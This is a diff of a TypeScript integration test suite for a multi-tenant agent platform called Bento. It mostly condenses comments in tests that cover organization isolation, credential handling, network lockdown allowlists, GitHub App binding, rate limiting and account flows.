   const bobStatus = (await (await as(bobToken)("/api/mcp/status")).json()) as { servers: { id: string }[] };
   assert.ok(!bobStatus.servers.some((s) => s.id === server.id), "a teammate does not see a personal server");
   const bobPatch = await as(bobToken)(`/api/mcp/${server.id}`, { method: "PATCH", body: JSON.stringify({ name: "x" }) });
@@ -1784,8 +1610,7 @@ test("a personal MCP server is invisible to teammates and governance-only to adm
   const bobDelete = await as(bobToken)(`/api/mcp/${server.id}`, { method: "DELETE" });
   assert.equal(bobDelete.status, 404);
 
-  // The admin sees it, named by owner, and may disable it, but cannot
-  // rename it or store a credential for it.
+  // The admin may disable it, but not rename it or store a credential.
   const adminStatus = (await (await as(adminToken)("/api/mcp/status")).json()) as {
     servers: { id: string; personal: boolean; ownerName: string | null }[];
   };
@@ -1797,16 +1622,11 @@ test("a personal MCP server is invisible to teammates and governance-only to adm
   const adminRename = await as(adminToken)(`/api/mcp/${server.id}`, { method: "PATCH", body: JSON.stringify({ name: "renamed" }) });
   assert.equal(adminRename.status, 403, "an admin may not edit a personal server's shape");
 
-  // The owner may remove it.
   const aliceDelete = await as(aliceToken)(`/api/mcp/${server.id}`, { method: "DELETE" });
   assert.equal(aliceDelete.status, 200, "the owner may remove their own personal server");
 });
 
-/**
- * Removing a member deletes their own MCP connections. The gateway
- * already stops serving them the moment they leave (it re-reads live
- * membership), so this is the hygiene that removes the rows.
- */
+/** The gateway already stops serving them by re-reading membership. */
 test("removing a member deletes their per-user MCP credentials", async () => {
   const admin = await jsonPost("/api/auth/sign-up/email", {
     email: "rm-admin@bento.test",
@@ -1842,8 +1662,7 @@ test("removing a member deletes their per-user MCP credentials", async () => {
     })
   ).json()) as { id: string };
 
-  // The leaver's own connection, inserted directly (the OAuth round trip
-  // is covered elsewhere).
+  // Inserted directly. The OAuth round trip is covered elsewhere.
   const [leaverRow] = await ctx.db.select({ id: user.id }).from(user).where(eq(user.email, "rm-leaver@bento.test"));
   await ctx.db.insert(mcpCredentials).values({
     serverId: server.id,
@@ -1866,11 +1685,7 @@ test("removing a member deletes their per-user MCP credentials", async () => {
   assert.equal(remaining.length, 0, "the removed member's MCP credential must be deleted");
 });
 
-/**
- * History names the person who moved the card. "by a person" told a
- * team nothing about who approved or dragged something, and the actor
- * was already stored; the list just never resolved them.
- */
+/** History resolves the stored actor to a name. */
 test("history names the person who moved the card", async () => {
   const signed = await jsonPost("/api/auth/sign-up/email", {
     email: "history-actor@bento.test",
@@ -1922,13 +1737,7 @@ test("history names the person who moved the card", async () => {
   assert.equal(moved.actorEmail, "history-actor@bento.test");
 });
 
-/**
- * Agent credentials come from the organization, never the server.
- *
- * This is the boundary that lets a hosted deployment run tenant agents
- * at all: an agent can read anything its sandbox can, so the operator's
- * own key must never be in there.
- */
+/** An agent can read anything in its sandbox, so the server's keys must stay out. */
 test("agent credentials are per organization and write only", async () => {
   const user = await jsonPost("/api/auth/sign-up/email", {
     email: "secrets@bento.test",
@@ -1953,11 +1762,9 @@ test("agent credentials are per organization and write only", async () => {
   assert.equal(listed.secrets[0]?.hint, "••••••••1234");
   assert.doesNotMatch(JSON.stringify(listed), /sk-ant-secret/, "no route may return the value");
 
-  // A name outside the catalog would be stored but never forwarded.
   const bogus = await jsonPost("/api/secrets", { name: "NOT_A_REAL_CREDENTIAL", value: "x" }, token);
   assert.equal(bogus.status, 400);
 
-  // Another organization sees none of it.
   const outsider = await jsonPost("/api/auth/sign-up/email", {
     email: "outsider-secrets@bento.test",
     password: "correct-horse-battery",
@@ -2050,8 +1857,7 @@ test("credential access follows current membership and mutation roles", async ()
   assert.equal(ownedProject.status, 201);
   const ownedProjectId = ((await ownedProject.json()) as { id: string }).id;
 
-  // The session still names this organization after membership is
-  // removed. Every secret route must re-read membership and refuse it.
+  // The session still names the organization. Membership must be re-read.
   await ctx.db
     .delete(member)
     .where(and(eq(member.userId, teammateId), eq(member.organizationId, organization.id)));
@@ -2129,8 +1935,7 @@ test("a GitHub App installation is bound to the active organization", async () =
             owner: "acme",
             url: "https://github.com/acme/api",
             cloneUrl: "https://github.com/acme/api.git",
-            // Outside the narrow set a person would type, but a branch
-            // git and GitHub both accept.
+            // An unusual branch name that git and GitHub both accept.
             defaultBranch: "release+2",
           }];
         },
@@ -2162,16 +1967,13 @@ test("a GitHub App installation is bound to the active organization", async () =
     assert.deepEqual(await status.json(), {
       configured: true,
       connected: true,
-      // An installation is a way to publish, which is the question the
-      // pull request controls actually ask.
+      // An installation is a way to publish.
       canPublish: true,
       canManage: true,
       installation: { accountLogin: "acme", accountType: "Organization" },
-      // This account was given a GitHub identity above, which is what
-      // let the install bind at all.
+      // True because this account was given a GitHub identity above.
       identityLinked: true,
-      // No GitHub sign in is configured on this test server, so there
-      // would be nothing to offer someone without one.
+      // No GitHub sign in is configured on this test server.
       canLinkIdentity: false,
     });
     const repositories = await app.request("/api/github/repositories", {
@@ -2197,8 +1999,7 @@ test("a GitHub App installation is bound to the active organization", async () =
       [{ githubRepoId: "99", repoUrl: "https://github.com/acme/api" }],
     );
 
-    // The base branch follows GitHub's default unless one is named, and
-    // clearing a named one asks GitHub again rather than keeping it.
+    // Clearing a named base branch asks GitHub for its default again.
     const [installed] = (await (
       await app.request(`/api/projects/${projectId}/repositories`, { headers: { authorization: `Bearer ${token}` } })
     ).json()) as { id: string; defaultBranch: string }[];
@@ -2250,17 +2051,7 @@ test("a GitHub App installation is bound to the active organization", async () =
   }
 });
 
-/**
- * The journey of an account that never touched GitHub to sign in.
- *
- * Binding an installation is only allowed for someone GitHub already
- * shows it to, and an account made with an email and a password has no
- * GitHub identity to ask. That used to be discovered on the way back
- * from GitHub, as a JSON refusal in a browser tab, with nothing on
- * offer that would fix it. Now the console can see the missing step
- * before it offers the button, every refusal names what to do, and
- * attaching an identity makes the same install work.
- */
+/** A password account has no GitHub identity, which binding an installation needs. */
 test("an account signed up with a password can install once GitHub is connected", async () => {
   const signedUp = await jsonPost("/api/auth/sign-up/email", {
     email: "password-only@bento.test",
@@ -2304,13 +2095,11 @@ test("an account signed up with a password can install once GitHub is connected"
     },
   } as unknown as NonNullable<AppContext["githubApp"]>;
 
-  /** What GitHub answers the user token with, per stage of the story. */
   let githubReply: () => Response = () => {
     throw new Error("GitHub must not be asked for a user with no linked account");
   };
   globalThis.fetch = (async () => githubReply()) as typeof fetch;
 
-  /** A signed install state, the way the console gets one. */
   async function beginInstall(): Promise<string> {
     const begin = await jsonPost("/api/github/install", {}, token);
     assert.equal(begin.status, 200);
@@ -2325,8 +2114,7 @@ test("an account signed up with a password can install once GitHub is connected"
     assert.equal(before.identityLinked, false, "signing up with a password leaves no GitHub identity");
     assert.equal(before.canLinkIdentity, true, "and GitHub sign in is configured, so one can be attached");
 
-    // Nothing here asks GitHub: without a token there is nobody to ask,
-    // and the throwing fetch above proves it.
+    // Without a token nothing asks GitHub, which the throwing fetch proves.
     const listed = await app.request("/api/github/installations", {
       headers: { authorization: `Bearer ${token}` },
     });
@@ -2335,8 +2123,6 @@ test("an account signed up with a password can install once GitHub is connected"
     assert.equal(connect.status, 403);
     assert.equal(((await connect.json()) as { code: string }).code, "GITHUB_IDENTITY_MISSING");
 
-    // Following the install through anyway comes back to the console
-    // with the reason, rather than to a page of JSON.
     const refused = await app.request(
       `/api/github/callback?installation_id=77&state=${encodeURIComponent(await beginInstall())}`,
       { headers: { authorization: `Bearer ${token}` } },
@@ -2344,8 +2130,7 @@ test("an account signed up with a password can install once GitHub is connected"
     assert.equal(refused.status, 302);
     assert.equal(refused.headers.get("location"), "/?github=identity");
 
-    // Connecting a GitHub account is what better-auth's link flow
-    // writes: one account row, with a usable token.
+    // What better-auth's link flow writes.
     await ctx.db.insert(account).values({
       id: "github-account-linked-after-signup",
       accountId: "54321",
@@ -2375,9 +2160,7 @@ test("an account signed up with a password can install once GitHub is connected"
     ).json()) as { connected: boolean };
     assert.equal(status.connected, true, "the same install now binds to the organization");
 
-    // A token GitHub no longer accepts is its own sentence: telling
-    // someone to install an App they already installed is what the old
-    // silence did.
+    // A token GitHub no longer accepts gets its own message.
     githubReply = () => new Response("", { status: 401 });
     const stale = await jsonPost("/api/github/connect", { installationId: "77" }, token);
     assert.equal(stale.status, 403);
@@ -2399,11 +2182,6 @@ test("an account signed up with a password can install once GitHub is connected"
   }
 });
 
-/**
- * Machine settings describe the machine a local server runs on. A
- * shared server has no such thing, and must not answer as though it
- * does: the reply would be about the operator's own laptop.
- */
 test("machine settings are absent on a shared server", async () => {
   const user = await jsonPost("/api/auth/sign-up/email", {
     email: "settings@bento.test",
@@ -2419,7 +2197,7 @@ test("machine settings are absent on a shared server", async () => {
   assert.deepEqual(body.logins, [], "and the machine's own logins are not even described");
   assert.equal(body.claude, undefined);
 
-  // Nor may a tenant turn sharing on for the machine hosting them.
+  // Nor may a tenant turn sharing on.
   const write = await app.request("/api/settings", {
     method: "PATCH",
     headers: { "content-type": "application/json", authorization: `Bearer ${token}` },
@@ -2428,12 +2206,7 @@ test("machine settings are absent on a shared server", async () => {
   assert.equal(write.status, 400, "a shared server has no machine settings to change");
 });
 
-/**
- * The plan-limit seam. The open source server has no plans; what it
- * has is ctx.entitlements, asked before an invitation is created and
- * before a card goes live. A stub provider proves both doors consult
- * it and pass its sentence through, without any billing code present.
- */
+/** A stub proves the invite and go-live doors both consult ctx.entitlements. */
 test("entitlement checks gate invitations and going live", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "capped@bento.test",
@@ -2489,9 +2262,7 @@ test("entitlement checks gate invitations and going live", async () => {
 
     assert.deepEqual(asked, [`member:${org.id}`, `feature:${org.id}`], "each door asked exactly once");
 
-    // The refusal must carry a message better-auth clients can read.
-    // {error} alone reached the console as "That did not work", which
-    // told nobody they had hit a plan limit.
+    // The refusal must carry a `message` better-auth clients can read.
     const inviteAgain = await jsonPost(
       "/api/auth/organization/invite-member",
       { email: "fifth@bento.test", role: "member", organizationId: org.id },
@@ -2500,7 +2271,6 @@ test("entitlement checks gate invitations and going live", async () => {
     const inviteBody = (await inviteAgain.json()) as { message?: string; error?: string };
     assert.match(inviteBody.message ?? "", /3 members/, "the client-readable field carries the reason");
 
-    // Allowed answers pass through: the card advances normally.
     ctx.entitlements = {
       async canAddMember() {
         return null;
@@ -2519,15 +2289,7 @@ test("entitlement checks gate invitations and going live", async () => {
   }
 });
 
-/**
- * The compute door.
- *
- * Going live is not the only moment a plan can run out: a card that
- * was already moving reaches its next stage later, and the team may
- * have spent everything in between. startRunIfIdle is where every
- * door that starts a run already converges, so it is the one place
- * this can be asked without the next door somebody adds forgetting.
- */
+/** startRunIfIdle asks about compute, since a moving card can outlive its plan. */
 test("a run is refused when the plan has no compute left", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "spent@bento.test",
@@ -2554,19 +2316,14 @@ test("a run is refused when the plan has no compute left", async () => {
     })
   ).json()) as { id: string };
 
-  // A card in the backlog has no stage to run on, so it goes live
-  // first. That transition is the other door's business; this test is
-  // about what happens at the next one.
+  // A backlog card has no stage to run on, so it goes live first.
   const live = await app.request(`/api/features/${feature.id}/advance`, {
     method: "POST",
     headers: { authorization: `Bearer ${token}` },
   });
   assert.equal(live.status, 200);
 
-  // Going live handed the card to the first stage's agent, so a run is
-  // already working it. "Busy" is the more specific answer and would
-  // win, which would test the wrong door: the card is settled first so
-  // the only reason left to refuse is the plan.
+  // Cancelled so the plan, not "busy", is the only reason left to refuse.
   await ctx.db.update(agentRuns).set({ status: "cancelled" }).where(eq(agentRuns.featureId, feature.id));
   const [settled] = await ctx.db
     .select({ agentProfileId: agentRuns.agentProfileId })
@@ -2580,8 +2337,7 @@ test("a run is refused when the plan has no compute left", async () => {
     async canAddMember() {
       return null;
     },
-    // Going live is allowed: this team has cards to spare, it has
-    // hours it does not have.
+    // The team has cards to spare but no hours.
     async canActivateFeature() {
       return null;
     },
@@ -2596,8 +2352,7 @@ test("a run is refused when the plan has no compute left", async () => {
       headers: { "content-type": "application/json", authorization: `Bearer ${token}` },
       body: JSON.stringify({ featureId: feature.id, agentProfileId: settled.agentProfileId }),
     });
-    // 402 rather than 409: nothing is busy, and there is something the
-    // team can do about it that waiting will not fix.
+    // 402 rather than 409: nothing is busy.
     assert.equal(started.status, 402);
     const body = (await started.json()) as { error: string; code?: string };
     assert.match(body.error, /5 agent hours/);
@@ -2608,12 +2363,7 @@ test("a run is refused when the plan has no compute left", async () => {
   }
 });
 
-/**
- * Seats are billed per person, so a deployment that charges for them
- * has to hear when the headcount moves. better-auth owns every route
- * that moves it, and an invitation holds a seat from the moment it is
- * created rather than from the moment it is accepted.
- */
+/** An invitation holds a seat from creation. */
 test("membership changes are announced to the deployment", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "seats@bento.test",
@@ -2647,14 +2397,11 @@ test("membership changes are announced to the deployment", async () => {
     assert.equal(invite.status, 200);
     const invitation = (await invite.json()) as { id: string };
 
-    // The announcement is fire and forget, so it lands just after the
-    // response rather than before it.
+    // Fire and forget, so it lands just after the response.
     await new Promise((resolve) => setTimeout(resolve, 50));
     assert.deepEqual(announced, [org.id], "creating an invitation holds a seat");
 
-    // Withdrawing it releases the seat, and the organization is found
-    // from the invitation itself: cancelling deletes the row that says
-    // which team it belonged to, so it has to be read first.
+    // The organization is read from the invitation before the handler runs.
     announced.length = 0;
     const cancelled = await jsonPost(
       "/api/auth/organization/cancel-invitation",
@@ -2665,7 +2412,6 @@ test("membership changes are announced to the deployment", async () => {
     await new Promise((resolve) => setTimeout(resolve, 50));
     assert.deepEqual(announced, [org.id], "withdrawing an invitation releases the seat");
 
-    // A route that changes nothing about the headcount says nothing.
     announced.length = 0;
     await app.request("/api/auth/organization/list", { headers: { authorization: `Bearer ${token}` } });
     await new Promise((resolve) => setTimeout(resolve, 50));
@@ -2675,11 +2421,7 @@ test("membership changes are announced to the deployment", async () => {
   }
 });
 
-/**
- * The plan check must never be aimed at a tenant the caller is not in.
- * Reading the organization straight from the body let anyone learn
- * another team's plan tier and headcount from the refusal sentence.
- */
+/** The plan check must never be aimed at a tenant the caller is not in. */
 test("the invite plan check ignores an organization the caller is not in", async () => {
   const victim = await jsonPost("/api/auth/sign-up/email", {
     email: "victim@bento.test",
@@ -2723,10 +2465,8 @@ test("the invite plan check ignores an organization the caller is not in", async
   }
 });
 
-/** Self-hosted multi mode without the cloud module: same absence. */
 test("no billing surface exists on a self-hosted multi install", async () => {
-  // Signed in, so the answer is about the route rather than the session:
-  // an anonymous probe is refused at the door with 401 either way.
+  // Signed in, so the answer is about the route, not the session.
   const signIn = await jsonPost("/api/auth/sign-in/email", {
     email: "owner@bento.test",
     password: "correct-horse-battery",
@@ -2736,14 +2476,7 @@ test("no billing surface exists on a self-hosted multi install", async () => {
   assert.equal(res.status, 404);
 });
 
-/**
- * The address has to be real before the account works.
- *
- * The gate follows SMTP by default, and this suite has none, so it is
- * turned on explicitly here: a deployment that can send mail must not
- * hand out sessions to unconfirmed addresses, and one that cannot send
- * mail must not lock everyone out. Both halves are worth pinning.
- */
+/** The gate follows SMTP by default and this suite has none, so it is set explicitly. */
 test("email verification gates sign in when the deployment can send mail", async () => {
   const gatedEnv = loadEnv({
     BENTO_MODE: "multi",
@@ -2782,7 +2515,6 @@ test("email verification gates sign in when the deployment can send mail", async
   });
   assert.equal(signIn.status, 403, "signing in is refused until the address is confirmed");
 
-  // Opening the link finishes the job.
   const link = /(?<url>http[^\s]*verify-email\?token=[^\s]+)/.exec(sent[0]!.text)?.groups?.url;
   assert.ok(link, "the email carries a usable link");
   const verify = await gatedApp.request(new URL(link).pathname + new URL(link).search);
@@ -2796,7 +2528,6 @@ test("email verification gates sign in when the deployment can send mail", async
   assert.equal(after.status, 200, "and then sign in works");
 });
 
-/** The reset email carries a token that actually changes the password. */
 test("a forgotten password can be reset from the emailed link", async () => {
   const sent: { to: string; subject: string; text: string }[] = [];
   const resetAuth = createAuth(ctx.env, ctx.db, {
@@ -2823,8 +2554,7 @@ test("a forgotten password can be reset from the emailed link", async () => {
   assert.equal(asked.status, 200);
   assert.equal(sent.length, 1);
   assert.match(sent[0]!.subject, /Reset your Bento password/);
-  // better-auth puts the token in the path and redirects the browser to
-  // the callback with it as a query parameter, so accept either shape.
+  // better-auth sends the token in the path or as a query parameter.
   const token =
     /reset-password\/([^\s?]+)/.exec(sent[0]!.text)?.[1] ?? /token=([^\s&]+)/.exec(sent[0]!.text)?.[1];
   assert.ok(token, `the email carries a token: ${sent[0]!.text}`);
@@ -2850,11 +2580,7 @@ test("a forgotten password can be reset from the emailed link", async () => {
   assert.notEqual(withOld.status, 200, "and the old one does not");
 });
 
-/**
- * Deleting an organization takes its work with it, and tells the
- * deployment first so a subscription can be cancelled. A tenant's rows
- * outliving its organization would be data nobody can reach or delete.
- */
+/** The deployment is told first, so a subscription can be cancelled. */
 test("deleting an organization removes its projects and notifies the deployment", async () => {
   const told: string[] = [];
   const hookedAuth = createAuth(ctx.env, ctx.db, {
@@ -2903,11 +2629,6 @@ test("deleting an organization removes its projects and notifies the deployment"
   assert.equal(orphan, undefined, "the organization's projects go with it");
 });
 
-/**
- * An owner cannot delete their account while they still own a team:
- * that would leave the organization without anyone who can manage it.
- * A member can still request the confirmation email.
- */
 test("an owner cannot delete their account while they still own an organization", async () => {
   const sent: string[] = [];
   const hookedAuth = createAuth(ctx.env, ctx.db, {
@@ -3019,7 +2740,7 @@ test("an owner cannot delete their account while they still own an organization"
     "a confirmation token is stored for a member",
   );
 
-  // The mail is sent after the 200, as a background task.
+  // The mail is sent after the 200, in the background.
   const deadline = Date.now() + 5_000;
   while (Date.now() < deadline && !sent.includes("Confirm deleting your Bento account")) {
     await new Promise((resolve) => setTimeout(resolve, 25));
@@ -3030,15 +2751,7 @@ test("an owner cannot delete their account while they still own an organization"
   );
 });
 
-/**
- * Bring your own key, structurally.
- *
- * A tenant's agents run on that tenant's credentials and nothing else:
- * the operator's environment must never reach a sandbox, because an
- * agent can read anything its sandbox can and one prompt injection
- * would take the key for every customer at once. Asserted here rather
- * than trusted, with the operator's environment deliberately full.
- */
+/** Asserted with the operator's environment deliberately full. */
 test("an operator's own keys never reach a tenant's agents", async () => {
   const previous = process.env.ANTHROPIC_API_KEY;
   process.env.ANTHROPIC_API_KEY = "sk-ant-operator-key-that-must-not-leak";
@@ -3049,7 +2762,6 @@ test("an operator's own keys never reach a tenant's agents", async () => {
     assert.equal(resolved.env.ANTHROPIC_API_KEY, undefined, "the operator's key is not offered");
     assert.deepEqual(resolved.missing, ["ANTHROPIC_API_KEY"], "and the run is told the tenant has none");
 
-    // The machine's own agent logins are equally out of bounds.
     assert.equal(await shouldShareAgentAuth(ctx), false);
     assert.deepEqual(await agentAuthEnv(ctx, { cli: "claude-code", authAlternatives: ["CLAUDE_CODE_OAUTH_TOKEN"] }), {});
   } finally {
@@ -3058,11 +2770,6 @@ test("an operator's own keys never reach a tenant's agents", async () => {
   }
 });
 
-/**
- * The network lockdown is opt in, owner or admin only, and refuses to
- * pretend: a deployment with nowhere safe to run agents says so rather
- * than storing a setting that would never be honoured.
- */
 test("network lockdown is refused when the deployment cannot honour it", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "locked@bento.test",
@@ -3091,12 +2798,7 @@ test("network lockdown is refused when the deployment cannot honour it", async (
   assert.match(((await refused.json()) as { error: string }).error, /BENTO_SANDBOX_RESTRICTED_NETWORK/);
 });
 
-/**
- * A sprite cannot lock its network, but a locked team on a sprite
- * deployment never gets a sprite: auto skips it and goes to Modal. So
- * the lock is offered whenever Modal is there to take those runs, and
- * refused on a sprite deployment that has nothing else.
- */
+/** Auto sends a locked team to Modal, so the lock needs Modal, not a lockable sprite. */
 test("network lockdown on a sprite deployment is offered when Modal can take the runs", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "sprite-modal-lock@bento.test",
@@ -3153,15 +2855,7 @@ test("network lockdown on a sprite deployment is offered when Modal can take the
   }
 });
 
-/**
- * A locked team on Modal names the sites its agents may still reach.
- * The list is validated the way the console validates it, plus the
- * public suffix list the console does not carry, so neither *.com nor
- * *.github.io is stored. Locking, and adding or enabling a team MCP
- * server while locked, puts that server's endpoint on the list, and a
- * person who removes it there has removed it. Personal servers and
- * disabled ones are never added.
- */
+/** Checked against the public suffix list too. Personal servers are never added. */
 test("a locked team's allowed sites refuse public suffix wildcards and pick up team MCP endpoints", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "allowlist-lock@bento.test",
@@ -3228,16 +2922,13 @@ test("a locked team's allowed sites refuse public suffix wildcards and pick up t
     assert.match(((await refused.json()) as { error: string }).error, /too broad/);
     assert.equal((await patch({ allowedHosts: ["*.github.io"] })).status, 400, "a private public suffix is as broad as *.com");
 
-    // Locking adds the enabled team server, not the disabled one or the personal one.
     const locked = await patch({ restrictNetwork: true });
     assert.deepEqual(await locked.json(), { restrictNetwork: true, allowedHosts: ["mcp.docs.example"] });
 
-    // A person removes it, and it stays removed.
     const edited = await patch({ allowedHosts: ["https://Registry.npmjs.org/", "*.example.com"] });
     assert.deepEqual(await edited.json(), { restrictNetwork: true, allowedHosts: ["registry.npmjs.org", "*.example.com"] });
     assert.deepEqual(await policy(), ["registry.npmjs.org", "*.example.com"]);
 
-    // A team server added while locked joins the list; a personal one does not.
     const added = await app.request("/api/mcp", {
       method: "POST",
       headers,
@@ -3252,7 +2943,6 @@ test("a locked team's allowed sites refuse public suffix wildcards and pick up t
     assert.equal(personal.status, 201);
     assert.deepEqual(await policy(), ["registry.npmjs.org", "*.example.com", "mcp.new.example"]);
 
-    // Enabling a team server joins it too.
     const enabled = await app.request(`/api/mcp/${off!.id}`, {
       method: "PATCH",
       headers,
@@ -3265,12 +2955,7 @@ test("a locked team's allowed sites refuse public suffix wildcards and pick up t
   }
 });
 
-/**
- * The lock applies to new cards. A card that already has a sprite
- * keeps it, and keeps the sprite's open network, so a live sprite row
- * does not stand in the lock's way. A project pinned to the sprite
- * does: every new card of it would need a machine that cannot lock.
- */
+/** A live sprite row does not block the lock. A project pinned to the sprite does. */
 test("network lockdown applies to new cards, so a live sprite does not block it but a pinned project does", async () => {
   const signup = await jsonPost("/api/auth/sign-up/email", {
     email: "sprite-lock@bento.test",
@@ -3354,8 +3039,7 @@ test("network lockdown applies to new cards, so a live sprite does not block it 
     const cleared = (await (await app.request("/api/team/policy", { headers })).json()) as { supported: boolean };
     assert.equal(cleared.supported, true, "a null project setting uses the default driver");
 
-    // "auto" is read the way the executor reads it: on this docker
-    // deployment it is docker, which can lock, whatever tokens are set.
+    // "auto" on this docker deployment is docker, which can lock.
     await ctx.db.update(projects).set({ sandboxProvider: "auto" }).where(eq(projects.id, project!.id));
     const onAuto = (await (await app.request("/api/team/policy", { headers })).json()) as { supported: boolean };
     assert.equal(onAuto.supported, true, "auto on a docker deployment provisions docker, which honours the lock");
@@ -3427,12 +3111,7 @@ test("the board mascots are on for everyone until dismissed", async () => {
   assert.equal((await app.request("/api/account/mascots")).status, 401);
 });
 
-/**
- * Guessing a password has to get expensive fast. The limit is stored
- * in Postgres rather than memory so it holds across instances, which
- * is the only version of this that means anything behind a load
- * balancer.
- */
+/** The limit is stored in Postgres, so it holds across instances. */
 test("repeated sign in attempts are rate limited", async () => {
   const limited = loadEnv({
     BENTO_MODE: "multi",
@@ -3463,12 +3142,7 @@ test("repeated sign in attempts are rate limited", async () => {
   );
 });
 
-/**
- * Guessing a password has to get expensive fast. The limit is stored
- * in Postgres rather than memory so it holds across instances, which
- * is the only version of this that means anything behind a load
- * balancer.
- */
+/** The limit is stored in Postgres, so it holds across instances. */
 test("repeated sign in attempts are rate limited", async () => {
   const limited = loadEnv({
     BENTO_MODE: "multi",
@@ -3501,17 +3175,7 @@ test("repeated sign in attempts are rate limited", async () => {
 
 
 
-/**
- * Every sign in lands in the user's organization.
- *
- * activeOrganizationId lives on the session, and only the console's
- * create-team screen ever called setActive: the very first session had
- * an organization and every later sign in had none. A session with no
- * organization sees an empty board and is told to "ask an organization
- * admin" by the GitHub dialog, with the owner asking themselves. The
- * session-create hook now stamps each new session with the user's
- * first membership, whatever the sign-in method.
- */
+/** The session-create hook stamps each session with the user's first membership. */
 test("a fresh sign in lands in the user's organization", async () => {
   const signUp = await jsonPost("/api/auth/sign-up/email", {
     email: "returning@bento.test",
@@ -3531,8 +3195,7 @@ test("a fresh sign in lands in the user's organization", async () => {
   const created = await jsonPost("/api/projects", { name: "The board", localPath: "/tmp" }, firstToken);
   assert.equal(created.status, 201);
 
-  // A second sign in mints a new session. Nothing calls set-active for
-  // it; the hook has to have done the equivalent already.
+  // Nothing calls set-active for this second session.
   const signIn = await jsonPost("/api/auth/sign-in/email", {
     email: "returning@bento.test",
     password: "correct-horse-battery",
@@ -3552,15 +3215,6 @@ test("a fresh sign in lands in the user's organization", async () => {
   assert.equal(status.canManage, true, "the owner must not be told to ask an organization admin");
 });
 
-/**
- * A project can start without a repository.
- *
- * On a hosted install the person naming a project is often not the one
- * who can connect the GitHub App, and requiring a repository at
- * creation chained the two: an organization with no installation could
- * not create a project at all. The name is enough; checkouts arrive
- * later through the repositories panel.
- */
 test("a project can be created before any repository is connected", async () => {
   const signUp = await jsonPost("/api/auth/sign-up/email", {
     email: "repoless@bento.test",
@@ -3590,13 +3244,7 @@ test("a project can be created before any repository is connected", async () => 
 });
 
 
-/**
- * Adopting an existing installation is the request-flow's second half:
- * a GitHub owner approved the request on GitHub, so no callback ever
- * reached us, and connect binds it after the fact. The GitHub side
- * cannot run in a test; the gates in front of it can, and they are
- * what keeps one tenant from adopting another's installation.
- */
+/** The gates here keep one tenant from adopting another's installation. */
 test("adopting a GitHub installation is gated to admins of a configured deployment", async () => {
   const owner = await jsonPost("/api/auth/sign-up/email", {
     email: "adopt-owner@bento.test",
@@ -3612,8 +3260,7 @@ test("adopting a GitHub installation is gated to admins of a configured deployme
   const org = (await orgRes.json()) as { id: string };
   await jsonPost("/api/auth/organization/set-active", { organizationId: org.id }, ownerToken);
 
-  // An owner is allowed through the role gate and stops at the missing
-  // App: this deployment has no GitHub App configured.
+  // An owner passes the role gate and stops at the missing GitHub App.
   const listed = await app.request("/api/github/installations", {
     headers: { authorization: `Bearer ${ownerToken}` },
   });
@@ -3621,8 +3268,7 @@ test("adopting a GitHub installation is gated to admins of a configured deployme
   const connected = await jsonPost("/api/github/connect", { installationId: "12345" }, ownerToken);
   assert.equal(connected.status, 503);
 
-  // A plain member is refused at the role gate, before configuration
-  // is even consulted.
+  // A plain member is refused at the role gate.
   const memberUser = await jsonPost("/api/auth/sign-up/email", {
     email: "adopt-member@bento.test",
     password: "correct-horse-battery",
@@ -3844,12 +3490,7 @@ test("the Slack webhook demands a valid signature", async () => {
   }
 });
 
-/**
- * The catalog is public data, but the "added" flag beside each entry is
- * not: it says what this team already runs. One org's additions must
- * never show as added to another, or the list quietly reports a
- * neighbour's tooling.
- */
+/** The "added" flag says what this team runs and must not cross organizations. */
 test("the catalog's added flag does not cross organizations", async () => {
   const one = await jsonPost("/api/auth/sign-up/email", {
     email: "cat-one@bento.test",
@@ -3882,8 +3523,7 @@ test("the catalog's added flag does not cross organizations", async () => {
   });
   assert.equal(added.status, 201);
 
-  // The catalog answers for both, and neither 500s when the registry is
-  // absent in this harness; the flag is what is under test.
+  // Neither 500s when the registry is absent in this harness.
   const seenByTwo = await as(twoToken)("/api/mcp/catalog");
   assert.equal(seenByTwo.status, 200, "any member may browse the catalog");
   const body = (await seenByTwo.json()) as { entries: { url: string; added: boolean }[] };
@@ -3903,8 +3543,7 @@ test("sign in and sign up outcomes reach PostHog through better-auth's own hooks
         properties: { method: u.method, route: u.route },
       }),
   };
-  // GitHub configured, so a social flow can start; nothing real behind
-  // it, so its callback can only refuse.
+  // GitHub is configured so a social flow can start, with nothing behind it.
   const socialEnv = loadEnv({
     BENTO_MODE: "multi",
     DATABASE_URL: testUrl,
@@ -3978,8 +3617,7 @@ test("sign in and sign up outcomes reach PostHog through better-auth's own hooks
   assert.equal(exceptions[0].userId, null);
   assert.equal(exceptions[0].properties?.$exception_fingerprint, "sign in failed:unknown:PROVIDER_NOT_FOUND");
 
-  // Coming back from GitHub with a state nobody issued: better-auth
-  // redirects to its error page, and that is a failed sign in.
+  // A state nobody issued redirects to the error page: a failed sign in.
   const callback = await socialApp.request("/api/auth/callback/github?code=abc&state=nope");
   assert.equal(callback.status, 302);
   assert.match(callback.headers.get("location") ?? "", /error=state_mismatch/);
@@ -3998,7 +3636,6 @@ test("sign in and sign up outcomes reach PostHog through better-auth's own hooks
   assert.equal(linking.status, 302);
   assert.equal(events.length, 7, "a refused link is not a failed sign in");
 
-  // Reading the session is not signing in.
   const token = right.headers.get("set-auth-token")!;
   const session = await socialApp.request("/api/auth/get-session", { headers: { authorization: `Bearer ${token}` } });
   assert.equal(session.status, 200);
